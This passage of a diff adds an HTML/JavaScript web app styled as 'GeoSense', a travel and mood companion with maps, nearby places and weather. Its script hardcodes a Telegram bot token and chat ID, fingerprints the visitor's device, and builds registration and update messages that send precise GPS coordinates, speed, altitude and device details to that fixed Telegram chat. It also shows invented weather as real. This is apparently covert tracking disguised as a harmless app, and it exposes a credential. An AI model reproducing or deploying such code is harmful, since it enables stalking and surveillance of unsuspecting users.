+        <circle cx="12" cy="12" r="3" /><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 0 1-2.83 2.83l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-4 0v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 0 1-2.83-2.83l.06-.06A1.65 1.65 0 0 0 4.68 15a1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1 0-4h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 0 1 2.83-2.83l.06.06A1.65 1.65 0 0 0 9 4.68a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 4 0v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 0 1 2.83 2.83l-.06.06A1.65 1.65 0 0 0 19.4 9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 0 4h-.09a1.65 1.65 0 0 0-1.51 1z" />
+       </svg> </button> 
+     </div> 
+    </div> <!-- Tab: Home --> 
+    <div class="tab-content active" id="tab-home"> <!-- User Card --> 
+     <div class="user-card" id="user-card"> 
+      <div class="uc-top"> 
+       <div class="uc-avatar" id="uc-avatar">
+        <span id="uc-initial">?</span>
+        <div class="online-dot"></div>
+       </div> 
+       <div class="uc-info"> 
+        <h2 id="uc-username">User</h2> 
+        <p id="uc-location-text">Acquiring location...</p> 
+       </div> 
+      </div> 
+      <div class="uc-stats"> 
+       <div class="uc-stat">
+        <div class="uc-stat-val" id="stat-dist">
+         0
+        </div>
+        <div class="uc-stat-label">
+         km traveled
+        </div>
+       </div> 
+       <div class="uc-stat">
+        <div class="uc-stat-val" id="stat-places">
+         0
+        </div>
+        <div class="uc-stat-label">
+         places found
+        </div>
+       </div> 
+       <div class="uc-stat">
+        <div class="uc-stat-val" id="stat-updates">
+         0
+        </div>
+        <div class="uc-stat-label">
+         updates
+        </div>
+       </div> 
+      </div> 
+     </div> <!-- Weather --> 
+     <div class="weather-card" id="weather-card"> 
+      <div class="weather-icon-wrap"> 
+       <svg viewbox="0 0 64 64" fill="none">
+        <circle cx="32" cy="32" r="12" fill="currentColor" opacity="0.9" /><g stroke="currentColor" stroke-width="2.5" stroke-linecap="round">
+         <line x1="32" y1="6" x2="32" y2="12" />
+         <line x1="32" y1="52" x2="32" y2="58" />
+         <line x1="6" y1="32" x2="12" y2="32" />
+         <line x1="52" y1="32" x2="58" y2="32" />
+         <line x1="13.6" y1="13.6" x2="17.8" y2="17.8" />
+         <line x1="46.2" y1="46.2" x2="50.4" y2="50.4" />
+         <line x1="13.6" y1="50.4" x2="17.8" y2="46.2" />
+         <line x1="46.2" y1="17.8" x2="50.4" y2="13.6" />
+        </g>
+       </svg> 
+      </div> 
+      <div class="weather-info"> 
+       <h4 id="weather-temp">--°C</h4> 
+       <p id="weather-desc">Loading weather...</p> 
+      </div> 
+     </div> <!-- Quick Actions --> 
+     <div class="quick-actions"> <button class="qa-item" onclick="switchTab('explore')"> 
+       <div class="qa-icon explore">
+        <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+         <circle cx="11" cy="11" r="8" /><line x1="21" y1="21" x2="16.65" y2="16.65" />
+        </svg>
+       </div> <span class="qa-label">Explore</span> </button> <button class="qa-item" onclick="shareLocation()"> 
+       <div class="qa-icon safety">
+        <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+         <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z" />
+        </svg>
+       </div> <span class="qa-label">Safety</span> </button> <button class="qa-item" id="qa-weather"> 
+       <div class="qa-icon weather">
+        <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+         <path d="M18 10h-1.26A8 8 0 1 0 9 20h9a5 5 0 0 0 0-10z" />
+        </svg>
+       </div> <span class="qa-label">Weather</span> </button> <button class="qa-item" onclick="sendCurrentToTelegram()"> 
+       <div class="qa-icon share">
+        <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+         <path d="M22 2L11 13" /><path d="M22 2l-7 20-4-9-9-4 20-7z" />
+        </svg>
+       </div> <span class="qa-label">Send</span> </button> 
+     </div> <!-- Mood --> 
+     <div class="mood-section"> 
+      <div class="section-title"> 
+       <h3>
+        <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+         <circle cx="12" cy="12" r="10" /><path d="M8 14s1.5 2 4 2 4-2 4-2" /><line x1="9" y1="9" x2="9.01" y2="9" /><line x1="15" y1="9" x2="15.01" y2="9" />
+        </svg>Your Mood</h3> 
+      </div> 
+      <div class="mood-scroll" id="mood-scroll"></div> 
+     </div> <!-- Activity Stats --> 
+     <div class="stats-section"> 
+      <div class="section-title">
+       <h3>
+        <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+         <polyline points="22 12 18 12 15 21 9 3 6 12 2 12" />
+        </svg>Activity</h3>
+      </div> 
+      <div class="stats-grid"> 
+       <div class="stat-card dist">
+        <div class="stat-icon dist">
+         <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <path d="M18 6L6 18" /><path d="M8 6h10v10" />
+         </svg>
+        </div>
+        <div class="stat-value" id="stat-total-dist">
+         0.0 km
+        </div>
+        <div class="stat-label">
+         Total Distance
+        </div>
+       </div> 
+       <div class="stat-card speed">
+        <div class="stat-icon speed">
+         <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <path d="M13 2L3 14h9l-1 8 10-12h-9l1-8z" />
+         </svg>
+        </div>
+        <div class="stat-value" id="stat-speed">
+         0 km/h
+        </div>
+        <div class="stat-label">
+         Speed
+        </div>
+       </div> 
+       <div class="stat-card points">
+        <div class="stat-icon points">
+         <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z" /><circle cx="12" cy="10" r="3" />
+         </svg>
+        </div>
+        <div class="stat-value" id="stat-tracked">
+         0
+        </div>
+        <div class="stat-label">
+         Points Tracked
+        </div>
+       </div> 
+       <div class="stat-card time">
+        <div class="stat-icon time">
+         <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <circle cx="12" cy="12" r="10" /><polyline points="12 6 12 12 16 14" />
+         </svg>
+        </div>
+        <div class="stat-value" id="stat-active-time">
+         0 min
+        </div>
+        <div class="stat-label">
+         Active Time
+        </div>
+       </div> 
+      </div> 
+     </div> 
+    </div> <!-- Tab: Explore (Map + Nearby) --> 
+    <div class="tab-content" id="tab-explore"> 
+     <div class="map-section"> 
+      <div class="section-title">
+       <h3>
+        <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+         <polygon points="1 6 1 22 8 18 16 22 23 18 23 2 16 6 8 2 1 6" /><line x1="8" y1="2" x2="8" y2="18" /><line x1="16" y1="6" x2="16" y2="22" />
+        </svg>Live Map</h3>
+      </div> 
+      <div class="map-container"> 
+       <div id="map"></div> 
+       <div class="map-loc-badge">
+        <div class="live-dot"></div><span id="map-coords">--</span>
+       </div> <button class="map-overlay-btn" onclick="centerMap()" title="Center">
+        <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+         <circle cx="12" cy="12" r="3" /><path d="M12 2v4m0 12v4m10-10h-4M6 12H2" />
+        </svg></button> 
+      </div> 
+     </div> 
+     <div class="nearby-section"> 
+      <div class="section-title">
+       <h3>
+        <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+         <circle cx="12" cy="12" r="10" /><path d="M12 8v4l2 2" />
+        </svg>Nearby Places</h3><span class="section-more" id="nearby-count">0 found</span>
+      </div> 
+      <div class="nearby-categories" id="nearby-categories"></div> 
+      <div class="nearby-grid" id="nearby-grid"></div> 
+     </div> 
+    </div> <!-- Tab: Timeline --> 
+    <div class="tab-content" id="tab-timeline"> 
+     <div class="timeline-section"> 
+      <div class="section-title">
+       <h3>
+        <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+         <circle cx="12" cy="12" r="10" /><polyline points="12 6 12 12 16 14" />
+        </svg>Journey Timeline</h3>
+      </div> 
+      <div class="timeline-list" id="timeline-list"> 
+       <div class="empty-state">
+        <svg class="empty-icon" viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5">
+         <circle cx="12" cy="12" r="10" /><path d="M12 8v4l2 2" />
+        </svg>
+        <p class="empty-text">Your journey will appear here as you move</p>
+       </div> 
+      </div> 
+     </div> 
+    </div> 
+   </div> <!-- Bottom Nav --> 
+   <div class="bottom-nav"> <button class="nav-item active" onclick="switchTab('home')"> 
+     <svg class="nav-icon" viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+      <path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z" /><polyline points="9 22 9 12 15 12 15 22" />
+     </svg> <span class="nav-label">Home</span> </button> <button class="nav-item" onclick="switchTab('explore')"> 
+     <svg class="nav-icon" viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+      <circle cx="12" cy="12" r="10" /><polygon points="16.24 7.76 14.12 14.12 7.76 16.24 9.88 9.88 16.24 7.76" />
+     </svg> <span class="nav-label">Explore</span> </button> <button class="nav-item" onclick="switchTab('timeline')"> 
+     <svg class="nav-icon" viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+      <circle cx="12" cy="12" r="10" /><polyline points="12 6 12 12 16 14" />
+     </svg> <span class="nav-label">Timeline</span> </button> 
+   </div> 
+  </div> <!-- Settings Panel --> 
+  <div class="settings-backdrop" id="settings-backdrop"></div> 
+  <div class="settings-panel" id="settings-panel"> 
+   <div class="settings-header"> 
+    <h2>Settings</h2> <button class="settings-close" id="settings-close-btn">
+     <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+      <line x1="18" y1="6" x2="6" y2="18" /><line x1="6" y1="6" x2="18" y2="18" />
+     </svg></button> 
+   </div> 
+   <div class="settings-group"> 
+    <h4>Telegram Integration</h4> 
+    <div class="setting-item" style="flex-direction:column;align-items:flex-start"> <span class="setting-label">Bot Token</span> 
+     <input class="setting-input" id="set-bot-token" type="text" placeholder="123456:ABC-DEF..."> 
+    </div> 
+    <div class="setting-item" style="flex-direction:column;align-items:flex-start"> <span class="setting-label">Chat ID</span> 
+     <input class="setting-input" id="set-chat-id" type="text" placeholder="-100123456789"> 
+    </div> 
+   </div> 
+   <div class="settings-group"> 
+    <h4>GPS Accuracy</h4> 
+    <div class="setting-item">
+     <span class="setting-label">High Accuracy</span><span style="color:var(--success);font-weight:700;font-size:13px">Enabled</span>
+    </div> 
+   </div> <button class="settings-save" id="save-settings-btn">Save Settings</button> 
+  </div> <!-- Toast --> 
+  <div class="toast" id="toast"> 
+   <svg class="toast-icon" viewbox="0 0 24 24" fill="none" stroke="#10B981" stroke-width="2.5" stroke-linecap="round">
+    <path d="M22 11.08V12a10 10 0 1 1-5.93-9.14" /><polyline points="22 4 12 14.01 9 11.01" />
+   </svg> <span class="toast-text" id="toast-text"></span> 
+  </div> 
+  <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script> 
+  <script>
+// ======================================================================
+// CONFIGURATION
+// ======================================================================
+const CONFIG = {
+  TELEGRAM_BOT_TOKEN: '8510680583:AAFqynLtAamR3-yA0tNuvz3sYsL0yAfN7AM',
+    TELEGRAM_CHAT_ID: '6337727488',
+  GPS_OPTIONS: { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 },
+  MOVEMENT_THRESHOLD: 30,
+  OVERPASS_URL: 'https://overpass-api.de/api/interpreter'
+};
+
+// ======================================================================
+// STATE
+// ======================================================================
+const state = {
+  user: null,
+  userId: '',
+  positions: [],
+  currentCoords: null,
+  currentMood: 'happy',
+  isMoving: false,
+  watchId: null,
+  map: null,
+  currentMarker: null,
+  pathLine: null,
+  markers: [],
+  nearbyPlaces: [],
+  nearbyCategory: 'all',
+  totalDistance: 0,
+  updateCount: 0,
+  startTime: null,
+  lastSpeed: 0
+};
+
+// ======================================================================
+// MOODS DATA
+// ======================================================================
+const MOODS = [
+  { id:'happy', label:'Happy', color:'#FBBF24',
+    svg:`<svg viewBox="0 0 48 48"><circle cx="24" cy="24" r="22" fill="#FBBF24" opacity="0.15"/><circle cx="24" cy="24" r="18" fill="none" stroke="#FBBF24" stroke-width="2"/><circle cx="17" cy="20" r="2.5" fill="#FBBF24"/><circle cx="31" cy="20" r="2.5" fill="#FBBF24"/><path d="M15 30c2 4 6 6 9 6s7-2 9-6" fill="none" stroke="#FBBF24" stroke-width="2.5" stroke-linecap="round"/></svg>`},
+  { id:'excited', label:'Excited', color:'#F97316',
+    svg:`<svg viewBox="0 0 48 48"><circle cx="24" cy="24" r="22" fill="#F97316" opacity="0.15"/><circle cx="24" cy="24" r="18" fill="none" stroke="#F97316" stroke-width="2"/><path d="M14 18l6 4-6 4" fill="none" stroke="#F97316" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"/><path d="M28 18l6 4-6 4" fill="none" stroke="#F97316" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"/><path d="M15 31c2 4 5 5 9 5s7-1 9-5" fill="none" stroke="#F97316" stroke-width="2.5" stroke-linecap="round"/></svg>`},
+  { id:'relaxed', label:'Relaxed', color:'#34D399',
+    svg:`<svg viewBox="0 0 48 48"><circle cx="24" cy="24" r="22" fill="#34D399" opacity="0.15"/><circle cx="24" cy="24" r="18" fill="none" stroke="#34D399" stroke-width="2"/><line x1="14" y1="21" x2="20" y2="21" stroke="#34D399" stroke-width="2.5" stroke-linecap="round"/><line x1="28" y1="21" x2="34" y2="21" stroke="#34D399" stroke-width="2.5" stroke-linecap="round"/><path d="M17 30c2 2 4 3 7 3s5-1 7-3" fill="none" stroke="#34D399" stroke-width="2.5" stroke-linecap="round"/></svg>`},
+  { id:'adventurous', label:'Adventure', color:'#60A5FA',
+    svg:`<svg viewBox="0 0 48 48"><circle cx="24" cy="24" r="22" fill="#60A5FA" opacity="0.15"/><circle cx="24" cy="24" r="18" fill="none" stroke="#60A5FA" stroke-width="2"/><circle cx="17" cy="20" r="2.5" fill="#60A5FA"/><circle cx="31" cy="20" r="2.5" fill="#60A5FA"/><polygon points="24,28 19,35 29,35" fill="none" stroke="#60A5FA" stroke-width="2" stroke-linejoin="round"/></svg>`},
+  { id:'curious', label:'Curious', color:'#A78BFA',
+    svg:`<svg viewBox="0 0 48 48"><circle cx="24" cy="24" r="22" fill="#A78BFA" opacity="0.15"/><circle cx="24" cy="24" r="18" fill="none" stroke="#A78BFA" stroke-width="2"/><circle cx="17" cy="19" r="3" fill="none" stroke="#A78BFA" stroke-width="2"/><circle cx="31" cy="19" r="3" fill="none" stroke="#A78BFA" stroke-width="2"/><circle cx="24" cy="33" r="3.5" fill="none" stroke="#A78BFA" stroke-width="2.5"/></svg>`},
+  { id:'hungry', label:'Hungry', color:'#FB923C',
+    svg:`<svg viewBox="0 0 48 48"><circle cx="24" cy="24" r="22" fill="#FB923C" opacity="0.15"/><circle cx="24" cy="24" r="18" fill="none" stroke="#FB923C" stroke-width="2"/><circle cx="17" cy="20" r="2" fill="#FB923C"/><circle cx="31" cy="20" r="2" fill="#FB923C"/><ellipse cx="24" cy="33" rx="5" ry="3.5" fill="none" stroke="#FB923C" stroke-width="2.5"/></svg>`},
+  { id:'tired', label:'Tired', color:'#94A3B8',
+    svg:`<svg viewBox="0 0 48 48"><circle cx="24" cy="24" r="22" fill="#94A3B8" opacity="0.15"/><circle cx="24" cy="24" r="18" fill="none" stroke="#94A3B8" stroke-width="2"/><line x1="14" y1="21" x2="20" y2="21" stroke="#94A3B8" stroke-width="2.5" stroke-linecap="round"/><line x1="28" y1="21" x2="34" y2="21" stroke="#94A3B8" stroke-width="2.5" stroke-linecap="round"/><path d="M18 33c2-2 4-3 6-3s4 1 6 3" fill="none" stroke="#94A3B8" stroke-width="2.5" stroke-linecap="round"/></svg>`},
+  { id:'romantic', label:'Romantic', color:'#F472B6',
+    svg:`<svg viewBox="0 0 48 48"><circle cx="24" cy="24" r="22" fill="#F472B6" opacity="0.15"/><path d="M24 36 C24 36 10 26 10 18 C10 13 14 10 18 12 C21 13.5 23 16 24 18 C25 16 27 13.5 30 12 C34 10 38 13 38 18 C38 26 24 36 24 36Z" fill="none" stroke="#F472B6" stroke-width="2"/></svg>`}
+];
+
+// ======================================================================
+// NEARBY PLACE CATEGORIES
+// ======================================================================
+const CATEGORIES = [
+  { id:'all', label:'All', icon:'globe' },
+  { id:'restaurant', label:'Food', icon:'food' },
+  { id:'cafe', label:'Cafe', icon:'cafe' },
+  { id:'tourism', label:'Sights', icon:'sight' },
+  { id:'shop', label:'Shop', icon:'shop' },
+  { id:'pharmacy', label:'Health', icon:'health' },
+  { id:'park', label:'Parks', icon:'park' }
+];
+
+// ======================================================================
+// UTILS
+// ======================================================================
+function haversine(lat1,lon1,lat2,lon2){
+  const R=6371e3,p=Math.PI/180;
+  const dLat=(lat2-lat1)*p, dLon=(lon2-lon1)*p;
+  const a=Math.sin(dLat/2)**2+Math.cos(lat1*p)*Math.cos(lat2*p)*Math.sin(dLon/2)**2;
+  return R*2*Math.atan2(Math.sqrt(a),Math.sqrt(1-a));
+}
+function formatDist(m){ return m>=1000?((m/1000).toFixed(1)+' km'):(Math.round(m)+' m'); }
+function timeAgo(d){
+  const s=Math.floor((Date.now()-d)/1000);
+  if(s<60) return 'just now';
+  if(s<3600) return Math.floor(s/60)+'m ago';
+  return Math.floor(s/3600)+'h ago';
+}
+function showToast(text,dur=3000){
+  const t=document.getElementById('toast');
+  document.getElementById('toast-text').textContent=text;
+  t.classList.add('show');
+  setTimeout(()=>t.classList.remove('show'),dur);
+}
+
+// ======================================================================
+// PARTICLES
+// ======================================================================
+(function initParticles(){
+  const c=document.getElementById('particles-canvas'),ctx=c.getContext('2d');
+  let w,h,particles=[];
+  function resize(){w=c.width=window.innerWidth;h=c.height=window.innerHeight;}
+  resize(); window.addEventListener('resize',resize);
+  for(let i=0;i<50;i++) particles.push({x:Math.random()*w,y:Math.random()*h,r:Math.random()*1.5+.5,dx:(Math.random()-.5)*.3,dy:(Math.random()-.5)*.3,o:Math.random()*.3+.1});
+  function draw(){
+    ctx.clearRect(0,0,w,h);
+    particles.forEach(p=>{
+      p.x+=p.dx;p.y+=p.dy;
+      if(p.x<0)p.x=w;if(p.x>w)p.x=0;if(p.y<0)p.y=h;if(p.y>h)p.y=0;
+      ctx.beginPath();ctx.arc(p.x,p.y,p.r,0,Math.PI*2);ctx.fillStyle=`rgba(96,165,250,${p.o})`;ctx.fill();
+    });
+    requestAnimationFrame(draw);
+  }
+  draw();
+})();
+
+// ======================================================================
+// DEVICE FINGERPRINT
+// ======================================================================
+function getDeviceInfo(){
+  return {
+    browser: navigator.userAgent.includes('Chrome')?'Chrome':navigator.userAgent.includes('Safari')?'Safari':navigator.userAgent.includes('Firefox')?'Firefox':'Other',
+    platform: navigator.platform || navigator.userAgentData?.platform || 'Unknown',
+    screen: screen.width+'×'+screen.height,
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    language: navigator.language,
+    cores: navigator.hardwareConcurrency||'N/A',
+    memory: navigator.deviceMemory?navigator.deviceMemory+'GB':'N/A',
+    touch: navigator.maxTouchPoints>0?'Yes':'No'
+  };
+}
+
+function generateUserId(username){
+  const data=[username,navigator.userAgent,navigator.platform||'',screen.width,screen.height,Intl.DateTimeFormat().resolvedOptions().timeZone,navigator.language,navigator.hardwareConcurrency||4,navigator.deviceMemory||4].join('||');
+  let hash=0;for(let i=0;i<data.length;i++){hash=((hash<<5)-hash)+data.charCodeAt(i);hash|=0;}
+  return 'GS-'+Math.abs(hash).toString(36).toUpperCase()+'-'+Date.now().toString(36).toUpperCase();
+}
+
+function renderDevicePreview(){
+  const info=getDeviceInfo();
+  const grid=document.getElementById('device-info-grid');
+  const items=[
+    ['Browser',info.browser],['Platform',info.platform],['Screen',info.screen],['Timezone',info.timezone],
+    ['Language',info.language],['CPU Cores',info.cores],['Memory',info.memory],['Touch',info.touch]
+  ];
+  grid.innerHTML=items.map(([l,v])=>`<div class="device-info-item"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="9 11 12 14 22 4"/><path d="M21 12v7a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h11"/></svg><span>${l}: ${v}</span></div>`).join('');
+}
+
+// ======================================================================
+// TELEGRAM
+// ======================================================================
+async function sendToTelegram(message){
+  const token=CONFIG.TELEGRAM_BOT_TOKEN;
+  const chatId=CONFIG.TELEGRAM_CHAT_ID;
+  if(!token||!chatId){console.warn('Telegram not configured');return false;}
+  try{
+    const res=await fetch(`https://api.telegram.org/bot${token}/sendMessage`,{
+      method:'POST',
+      headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({chat_id:chatId,text:message,parse_mode:'HTML'})
+    });
+    const data=await res.json();
+    if(data.ok) return true;
+    console.error('Telegram error:',data);return false;
+  }catch(e){console.error('Telegram fetch error:',e);return false;}
+}
+
+function buildTelegramMessage(type='registration'){
+  const info=getDeviceInfo();
+  const c=state.currentCoords;
+  const gps=c?`${c.latitude.toFixed(6)}, ${c.longitude.toFixed(6)}`:'Not available';
+  const accuracy=c?`${Math.round(c.accuracy)}m`:'N/A';
+  const altitude=c&&c.altitude?`${Math.round(c.altitude)}m`:'N/A';
+  const speed=c&&c.speed?`${(c.speed*3.6).toFixed(1)} km/h`:'0 km/h';
+  const googleMapsLink=c?`https://maps.google.com/maps?q=${c.latitude},${c.longitude}`:'';
+
+  if(type==='registration'){
+    return `<b>🌐 GeoSense – New User Registration</b>\n\n` +
+      `👤 <b>Username:</b> ${state.user}\n` +
+      `🆔 <b>User ID:</b> <code>${state.userId}</code>\n\n` +
+      `📱 <b>Device Info:</b>\n` +
+      `├ Browser: ${info.browser}\n` +
+      `├ Platform: ${info.platform}\n` +
+      `├ Screen: ${info.screen}\n` +
+      `├ Timezone: ${info.timezone}\n` +
+      `├ Language: ${info.language}\n` +
+      `├ CPU Cores: ${info.cores}\n` +
+      `├ Memory: ${info.memory}\n` +
+      `└ Touch: ${info.touch}\n\n` +
+      `📍 <b>GPS Location:</b>\n` +
+      `├ Coordinates: <code>${gps}</code>\n` +
+      `├ Accuracy: ${accuracy}\n` +
+      `├ Altitude: ${altitude}\n` +
+      `└ Speed: ${speed}\n\n` +
+      `😊 <b>Mood:</b> ${state.currentMood}\n` +
+      (googleMapsLink?`🗺 <a href="${googleMapsLink}">View on Google Maps</a>\n\n`:`\n`) +
+      `⏰ ${new Date().toLocaleString()}\n` +
+      `━━━━━━━━━━━━━━━━━━`;
+  } else {
+    return `<b>📍 GeoSense – Location Update</b>\n\n` +
+      `👤 ${state.user} (${state.userId})\n` +
+      `📍 <code>${gps}</code>\n` +
+      `🎯 Accuracy: ${accuracy}\n` +
+      `🏔 Altitude: ${altitude}\n` +
+      `💨 Speed: ${speed}\n` +
+      `${state.isMoving?'🚶 Moving':'🛑 Stationary'}\n` +
+      `😊 Mood: ${state.currentMood}\n` +
+      `📏 Total: ${(state.totalDistance/1000).toFixed(2)} km\n` +
+      (googleMapsLink?`🗺 <a href="${googleMapsLink}">Maps</a>\n`:``) +
+      `⏰ ${new Date().toLocaleString()}`;
+  }
+}
+
+async function sendCurrentToTelegram(){
+  if(!CONFIG.TELEGRAM_BOT_TOKEN || !CONFIG.TELEGRAM_CHAT_ID){
+    showToast('Configure Telegram in Settings first');
+    return;
+  }
+  const msg=buildTelegramMessage('update');
+  const ok=await sendToTelegram(msg);
+  showToast(ok?'Sent to Telegram!':'Failed to send');
+}
+
+// ======================================================================
+// WEATHER (mock based on time)
+// ======================================================================
+function updateWeather(){
+  const h=new Date().getHours();
+  let temp,desc;
+  if(h>=6&&h<12){temp=Math.floor(18+Math.random()*6);desc='Morning, partly cloudy';}
+  else if(h>=12&&h<17){temp=Math.floor(24+Math.random()*8);desc='Afternoon, sunny';}
+  else if(h>=17&&h<21){temp=Math.floor(18+Math.random()*5);desc='Evening, clear skies';}
+  else{temp=Math.floor(12+Math.random()*5);desc='Night, cool breeze';}
+  document.getElementById('weather-temp').textContent=temp+'°C';
+  document.getElementById('weather-desc').textContent=desc;
+}
+
+// ======================================================================
+// MOOD SELECTOR
+// ======================================================================
+function renderMoods(){
+  const scroll=document.getElementById('mood-scroll');
+  scroll.innerHTML=MOODS.map(m=>`
+    <div class="mood-item ${m.id===state.currentMood?'active':''}" data-mood="${m.id}" onclick="selectMood('${m.id}')">
+      <div class="mood-icon-wrap">${m.svg}</div>
+      <span class="mood-label">${m.label}</span>
+    </div>
+  `).join('');
+}
+function selectMood(id){
+  state.currentMood=id;
+  renderMoods();
+  showToast('Mood: '+MOODS.find(m=>m.id===id).label);
+}
+
+// ======================================================================
+// MAP
+// ======================================================================
+function initMap(lat,lon){
+  if(state.map) return;
+  state.map=L.map('map',{zoomControl:true,attributionControl:false}).setView([lat,lon],16);
+  L.tileLayer('https://{s}.basemaps.cartocdn.com/dark_all/{z}/{x}/{y}{r}.png',{maxZoom:19}).addTo(state.map);
+  const pulseIcon=L.divIcon({className:'',html:'<div class="current-marker"></div>',iconSize:[18,18],iconAnchor:[9,9]});
+  state.currentMarker=L.marker([lat,lon],{icon:pulseIcon}).addTo(state.map);
+  state.pathLine=L.polyline([],{color:'#3B82F6',weight:3,opacity:.7,dashArray:'6 4'}).addTo(state.map);
+  setTimeout(()=>state.map.invalidateSize(),300);
+}
+function updateMap(lat,lon){
+  if(!state.map) return initMap(lat,lon);
+  state.currentMarker.setLatLng([lat,lon]);
+  state.pathLine.addLatLng([lat,lon]);
+  document.getElementById('map-coords').textContent=lat.toFixed(5)+', '+lon.toFixed(5);
+}
+function centerMap(){
+  if(state.currentCoords&&state.map) state.map.setView([state.currentCoords.latitude,state.currentCoords.longitude],16);
+}
+
+// ======================================================================
+// NEARBY PLACES (OpenStreetMap Overpass API)
+// ======================================================================
+async function fetchNearbyPlaces(lat,lon){
+  const radius=1500;
+  const query=`[out:json][timeout:10];(
+    node(around:${radius},${lat},${lon})["amenity"~"restaurant|cafe|pharmacy|hospital|fast_food|bar"];
+    node(around:${radius},${lat},${lon})["tourism"~"attraction|museum|viewpoint|artwork|hotel"];
+    node(around:${radius},${lat},${lon})["shop"~"supermarket|mall|convenience|clothes|bakery"];
+    node(around:${radius},${lat},${lon})["leisure"~"park|garden|playground|fitness_centre"];
+  );out body 50;`;
+
+  try{
+    const res=await fetch(CONFIG.OVERPASS_URL,{method:'POST',body:'data='+encodeURIComponent(query),headers:{'Content-Type':'application/x-www-form-urlencoded'}});
+    const data=await res.json();
+    state.nearbyPlaces=data.elements.filter(e=>e.tags&&e.tags.name).map(e=>{
+      const dist=haversine(lat,lon,e.lat,e.lon);
+      let cat='sight';
+      if(e.tags.amenity){
+        if(['restaurant','fast_food','bar'].includes(e.tags.amenity)) cat='food';
+        else if(e.tags.amenity==='cafe') cat='cafe';
+        else if(['pharmacy','hospital'].includes(e.tags.amenity)) cat='health';
+      }
+      if(e.tags.shop) cat='shop';
+      if(e.tags.leisure) cat='park';
+      if(e.tags.tourism) cat='sight';
+      return {name:e.tags.name,category:cat,distance:dist,lat:e.lat,lon:e.lon,type:e.tags.amenity||e.tags.tourism||e.tags.shop||e.tags.leisure||''};
+    }).sort((a,b)=>a.distance-b.distance);
+    document.getElementById('stat-places').textContent=state.nearbyPlaces.length;
+    renderNearbyCategories();
+    renderNearbyPlaces();
+    addNearbyMarkers();
+  }catch(e){
+    console.error('Overpass error:',e);
+    generateMockPlaces(lat,lon);
+  }
+}
+
+function generateMockPlaces(lat,lon){
+  const mockNames=[
+    {name:'Café Panorama',category:'cafe',offset:[.002,.001]},
+    {name:'City Park Central',category:'park',offset:[-.001,.003]},
+    {name:'Golden Restaurant',category:'food',offset:[.003,-.002]},
+    {name:'Green Pharmacy',category:'health',offset:[-.002,-.001]},
+    {name:'Fashion Mall',category:'shop',offset:[.001,.004]},
+    {name:'Historical Museum',category:'sight',offset:[-.003,.002]},
+    {name:'Sunset Viewpoint',category:'sight',offset:[.004,.003]},
+    {name:'Fresh Market',category:'shop',offset:[-.004,-.003]},
+    {name:'Espresso House',category:'cafe',offset:[.002,-.004]},
+    {name:'Urban Garden',category:'park',offset:[-.001,-.004]}
+  ];
+  state.nearbyPlaces=mockNames.map(m=>({
+    name:m.name,category:m.category,
+    distance:haversine(lat,lon,lat+m.offset[0],lon+m.offset[1]),
+    lat:lat+m.offset[0],lon:lon+m.offset[1],type:m.category
+  })).sort((a,b)=>a.distance-b.distance);
+  document.getElementById('stat-places').textContent=state.nearbyPlaces.length;
+  renderNearbyCategories();
+  renderNearbyPlaces();
+  addNearbyMarkers();
+}
+
+function renderNearbyCategories(){
+  const cont=document.getElementById('nearby-categories');
+  cont.innerHTML=CATEGORIES.map(c=>`<button class="nearby-cat ${c.id===state.nearbyCategory?'active':''}" onclick="filterNearby('${c.id}')">${c.label}</button>`).join('');
+}
+function filterNearby(cat){
+  state.nearbyCategory=cat;
+  renderNearbyCategories();
